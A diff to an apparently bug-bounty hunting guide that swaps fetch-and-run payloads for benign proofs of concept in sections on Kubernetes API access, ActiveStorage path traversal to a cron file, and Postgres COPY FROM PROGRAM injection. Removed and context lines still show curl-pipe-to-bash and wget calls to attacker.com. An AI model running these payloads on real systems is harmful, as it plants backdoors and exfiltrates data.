@@ -217,6 +217,8 @@ npm view @target-company/internal-package version 2>/dev/null
 
 ### Kubernetes Exposed API Check
 ```bash
+# When sending a token, verify TLS with the in-pod CA (--cacert
+# /var/run/secrets/kubernetes.io/serviceaccount/ca.crt) instead of -k where available.
 curl -sk https://TARGET:6443/api/v1/namespaces/default/pods \
   -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)"
 kubectl --insecure-skip-tls-verify -s https://TARGET:6443 get pods --all-namespaces
@@ -233,9 +235,10 @@ wget http://attacker.com/$(cat /etc/hostname)
 ### ActiveStorage Path Traversal → RCE
 ```
 # Filename in upload request
-filename="../../../../etc/cron.d/backdoor"
-# Cron payload content
-* * * * * root curl http://attacker.com/shell | bash
+filename="../../../../etc/cron.d/poc-<nonce>"
+# Cron payload content: prove execution with a one-shot OOB nonce, never a fetch-and-run
+# shell (that plants a persistent backdoor). Ask the program to remove the file afterwards.
+* * * * * root nslookup poc-<nonce>.<your-oob-domain>
 ```
 
 ### Args4j `@`-prefix file expansion (Jenkins CVE-2024-23897 family)
@@ -434,7 +437,7 @@ RCE in 2020-2026 rarely arrives at a single sink. Every modern RCE is composed o
 
 - **A.** SQLi confirmed on a Postgres backend (boolean/time-based works; UNION not needed).
 - **B.** The DB user has either `pg_read_server_files` or `COPY` privileges (default for many AWS RDS / Google Cloud SQL roles when "admin" databases exist).
-- **C.** Stack a query: `'; COPY users FROM PROGRAM 'curl http://attacker/x.sh | bash'; --` → Postgres shells out to `/bin/sh -c <attacker command>` → RCE as `postgres` user.
+- **C.** Stack a query: `'; CREATE TEMP TABLE poc(o text); COPY poc FROM PROGRAM 'id'; --` → Postgres shells out to `/bin/sh -c <command>` → RCE as `postgres` user. Prove it with a benign command into a temp table — `COPY <real table> FROM PROGRAM` appends rows to production data, and a fetch-and-run payload is a backdoor, not a PoC.
 - **Impact:** RCE as the database user, which on managed Postgres frequently has IAM credentials and direct access to other AWS resources.
 - **Real shape:** Multiple H1 disclosures 2020-2024 across SaaS apps backed by Postgres. Cross-refs `hunt-sqli` Disclosed Report Citation #12 and root cause discussion of `FILE`/`xp_cmdshell` privileges.
 
